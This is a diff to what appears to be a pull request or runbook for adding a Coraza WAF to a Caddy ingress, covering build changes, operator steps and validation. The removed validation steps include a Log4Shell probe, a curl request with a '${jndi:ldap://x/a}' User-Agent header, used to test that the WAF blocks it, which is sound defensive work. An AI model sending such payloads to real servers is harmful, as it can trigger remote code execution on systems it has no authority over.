@@ -33,54 +33,48 @@ lives in the Caddy build, not the daemon's `go.mod`):
   `CONTAINARIUM_NETWORK_POLICY_ENFORCE=1` arms blocking — the same observe-then-arm
   gate as the kernel tiers.
 
-## What this PR does NOT do (deferred)
+## Since #4052 and #4053
 
-- It does **not** build or deploy the custom Caddy binary — that's an operator
-  step (below). `xcaddy` + network access are needed, and the binary deploys into
-  the `core-caddy` LXC. Pure-Go layers (build-arg gating, handler JSON, injection)
-  are unit-tested; the actual block requires the deployed binary.
-- Per-tenant / per-route WAF selection (vs. the current all-HTTP-routes toggle),
-  TLS-passthrough routes (no termination → nothing to inspect), and the
-  scanner→virtual-patch-rule hook are follow-ups.
+- The Caddy release asset (`make build-caddy`) and the daemon's source-build
+  fallback carry a pinned `coraza-caddy/v2`. The handler sets `load_owasp_crs`,
+  without which Caddy rejects the config.
+- Before emitting the handler the daemon asks the edge Caddy whether it has the
+  module. If it does not, routes are programmed **without** the WAF and the
+  daemon logs a warning.
+- Turning the WAF on or off, or changing the engine mode, reaches existing
+  routes on the next route sync. Routes are replaced in place.
+
+## Not covered
+
+- Per-tenant selection (the toggle is all HTTP and gRPC routes), failure modes,
+  status, and audit-log events for ingress hits.
+- TLS-passthrough routes (no termination, so nothing to inspect).
+- A Caddy already installed without the module is **not** reinstalled by the
+  daemon; see step 1.
 
 ## Enabling it (operator runbook)
 
-1. **Build a Caddy with the coraza module.** The daemon does this automatically
-   when `CaddyConfig.WAF` is set (it runs `xcaddy build … --with
-   github.com/corazawaf/coraza-caddy/v2`). To pre-build manually:
+1. **Check the edge Caddy has the module:**
    ```sh
-   xcaddy build \
-     --with github.com/caddy-dns/<provider> \
-     --with github.com/mholt/caddy-l4 \
-     --with github.com/corazawaf/coraza-caddy/v2 \
-     --output /usr/local/bin/caddy
-   caddy list-modules | grep http.handlers.waf   # must be present
+   caddy list-modules | grep http.handlers.waf
    ```
-   Deploy that binary into the `core-caddy` LXC (replacing stock `/usr/bin/caddy`)
-   and restart Caddy.
+   A host provisioned from a release that predates #4053 does not. Replace
+   `/usr/bin/caddy` in the ingress container with the release's
+   `caddy-linux-amd64` asset (verify its checksum) and restart Caddy.
 2. **Start the daemon with the opt-ins:**
    ```sh
-   CONTAINARIUM_WAF_INGRESS=1          # prepend the WAF handler to ingress routes
+   CONTAINARIUM_WAF_INGRESS=1          # put the WAF handler on ingress routes
    # CONTAINARIUM_NETWORK_POLICY_ENFORCE=1   # add this to BLOCK; omit to soak (DetectionOnly)
    ```
-   New routes programmed by the daemon now carry the WAF handler. (Existing routes
-   pick it up when re-programmed.)
 
-## Validation (backend, not CI)
+## Validation
 
-Needs the deployed coraza Caddy + a tenant HTTP app. Not runnable in CI / on the
-dev mac (custom Caddy build + a live ingress path).
+`.github/workflows/waf-caddy-e2e.yml` runs the release asset: a Log4Shell header
+split across two writes over TLS gets a 403 when armed, reaches the server with
+the WAF off, and passes with a rule 944150 log line in DetectionOnly.
 
-1. With `WAF_INGRESS=1` but **no** ENFORCE (DetectionOnly): send a Log4Shell
-   probe to a tenant app's public URL —
-   `curl -H 'User-Agent: ${jndi:ldap://x/a}' https://<app>.<base-domain>/` — and
-   confirm Caddy's log shows a CRS match (rule 944xxx) and the request **still
-   reaches the app** (observe-only).
-2. Add `ENFORCE=1`, re-program the route, repeat: the request now gets a **403**
-   from Coraza and never reaches the app, while a benign request still passes.
-3. Confirm a **TLS** Log4Shell (same probe over HTTPS) is caught — the win over
-   Tier 2: Caddy terminated TLS, so Coraza saw the decrypted header.
-4. Confirm non-WAF tenants / routes are unaffected (byte-identical routing).
+Still to check on a deployed host: the same probe against a tenant app's public
+URL, through the real certificate and ingress path.
 
 ## Honest scope
 
